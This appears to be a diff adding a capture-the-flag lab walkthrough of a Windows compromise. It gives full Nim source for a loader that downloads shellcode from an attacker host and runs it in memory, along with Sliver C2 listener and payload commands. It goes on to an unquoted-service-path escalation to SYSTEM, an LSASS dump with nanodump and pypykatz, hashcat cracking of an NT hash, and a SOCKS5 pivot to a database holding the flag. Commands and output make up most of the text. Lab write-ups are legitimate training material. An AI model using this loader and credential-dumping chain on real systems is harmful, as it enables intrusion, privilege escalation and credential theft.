@@ -1,0 +1,182 @@
+upload this starger called up.nim (nim is the language programming)
+
+```perl
+import winim/lean
+import httpclient
+
+func toByteSeq*(str: string): seq[byte] {.inline.} =
+  @(str.toOpenArrayByte(0, str.high))
+
+proc DownloadExecute(url: string): void =
+  var client = newHttpClient()
+  var response: string = client.getContent(url)
+
+  var shellcode: seq[byte] = toByteSeq(response)
+  let tProcess = GetCurrentProcessId()
+  var pHandle: HANDLE = OpenProcess(PROCESS_ALL_ACCESS, FALSE, tProcess)
+  defer: CloseHandle(pHandle)
+
+  let rPtr = VirtualAllocEx(pHandle, NULL, cast[SIZE_T](len(shellcode)), 0x3000, PAGE_EXECUTE_READ_WRITE)
+  copyMem(rPtr, addr shellcode[0], len(shellcode))
+
+  let f = cast[proc() {.nimcall.}](rPtr)
+  f()
+
+when defined(windows):
+  when isMainModule:
+    DownloadExecute("http://10.200.19.238/shell.exe")
+
+```
+
+Compile it
+
+```perl
+nim c -d:release -d:mingw --cpu:amd64 --passL:"-static" -d:silent up.nim
+```
+
+create an mtls listener and a shell.exe payload with shellcode
+
+```perl
+[server] sliver > mtls --lhost 10.200.19.238 --lport 2222
+[server] sliver > generate --mtls 10.200.19.238:2222 --os windows --format shellcode --save ./shell.exe
+```
+
+![image.png](attachment:b3f920f8-53bb-405a-a42a-2a3713d917be:image.png)
+
+Execute up.exe and got a shell on sliver the run sharpchrome
+
+![image.png](attachment:63294de7-80c1-41f5-a701-330c73e92a85:image.png)
+
+login as b.morgan through xfreerdp
+
+look for unquoted path, find a service NoteTakingSvc, move up.exe to C:\Program Files\Note Taking App, rename it as notes.exe, execute it and gain a system shell
+
+```perl
+PS C:\Users\b.morgan> cmd /c 'wmic service get name,displayname,pathname,startmode |findstr /i "auto" |findstr /i /v "c:\windows\\" |findstr /i /v """'
+Note Taking Service                                                                 NoteTakingSvc                              C:\Program Files\Note Taking App\notes.exe
+```
+
+```perl
+PS C:\Program Files\Note Taking App> cp C:\xampp\htdocs\hacksmarter\up.exe .
+PS C:\Program Files\Note Taking App> move up.exe notes.exe
+PS C:\Program Files\Note Taking App> sc.exe start NoteTakingSvc
+```
+
+```perl
+[server] sliver > sessions
+
+ID         Transport   Remote Address      Hostname          Username              Operating System   Health
+
+========== =========== =================== ================= ===================== ================== =========
+ae8ef026   mtls        10.1.129.83:49813   EC2AMAZ-IBNMCK4   NT AUTHORITY\SYSTEM   windows/amd64      [ALIVE]
+[server] sliver > sessions -i 3f0d5797
+
+[*] Active session ITCHY_MARACAS (3f0d5797)
+```
+
+Dump NT hashes and decrypt with hashcat
+
+```perl
+take PID from lsass
+
+[server] sliver (ITCHY_MARACAS) > nanodump 632 filedump 1 PMDM
+
+[*] Successfully executed nanodump (coff-loader)
+[*] Got output:
+Done, to download the dump run:
+download filedump
+to get the secretz run:
+python3 -m pypykatz lsa minidump filedump
+
+[server] sliver (ITCHY_MARACAS) > download filedump
+[*] Wrote 10952762 bytes (1 file successfully, 0 files unsuccessfully) to /root/filedump
+
+└─# python3 -m pypykatz lsa minidump filedump
+username p.richardson
+domainname EC2AMAZ-IBNMCK4
+logon_server EC2AMAZ-IBNMCK4
+logon_time 2025-11-21T04:48:10.749933+00:00
+sid S-1-5-21-2241703281-3926990712-2237856116-1006
+luid 299239
+        == MSV ==
+                Username: p.richardson
+                Domain: EC2AMAZ-IBNMCK4
+                LM: NA
+                NT: c2c67b565cbf45f1c6b47c9d20ab138b
+
+```
+
+```perl
+└─# hashcat -a 0  hash.txt /usr/share/wordlists/rockyou.txt -O
+
+c2c67b565cbf45f1c6b47c9d20ab138b:^^CThacker66
+```
+
+start proxy in order to reach 3306 port from sqlserver machine
+
+```perl
+[server] sliver (ITCHY_MARACAS) > socks5 start
+
+[*] Started SOCKS5 127.0.0.1 1081  
+⚠️  In-band SOCKS proxies can be a little unstable depending on protocol
+
+```
+
+configure /etc/proxychain4
+
+```perl
+....
+#
+[ProxyList]
+# add proxy here ...
+# meanwile
+# defaults set to "tor"
+#socks4         127.0.0.1 9050
+socks5 127.0.0.1 1081
+
+```
+
+run mysql
+
+```perl
+┌──(root㉿kali)-[~]
+└─# proxychains -q mysql -u p.richardson -p -h sqlsrv.hacksmarter -P 3306 --skip-ssl
+```
+
+get the flag
+
+```perl
+MariaDB [(none)]> show databases;
++--------------------+
+| Database           |
++--------------------+
+| hacksmarter_db     |
+| information_schema |
++--------------------+
+2 rows in set (0.163 sec)
+
+MariaDB [(none)]> use hacksmarter_db;
+Reading table information for completion of table and column names
+You can turn off this feature to get a quicker startup with -A
+
+Database changed
+MariaDB [hacksmarter_db]> show tables;
++--------------------------+
+| Tables_in_hacksmarter_db |
++--------------------------+
+| final_config             |
++--------------------------+
+1 row in set (0.161 sec)
+
+MariaDB [hacksmarter_db]> select * from final_config;
++----+-----------------+----------------------------------------+
+| id | key_name        | key_value                              |
++----+-----------------+----------------------------------------+
+|  1 | admin_api_token | FLAG{b64f49553d5c441652e95697a2c5949e} |
+|  2 | system_status   | Operational                            |
++----+-----------------+----------------------------------------+
+2 rows in set (0.160 sec)
+
+MariaDB [hacksmarter_db]> 
+
+```
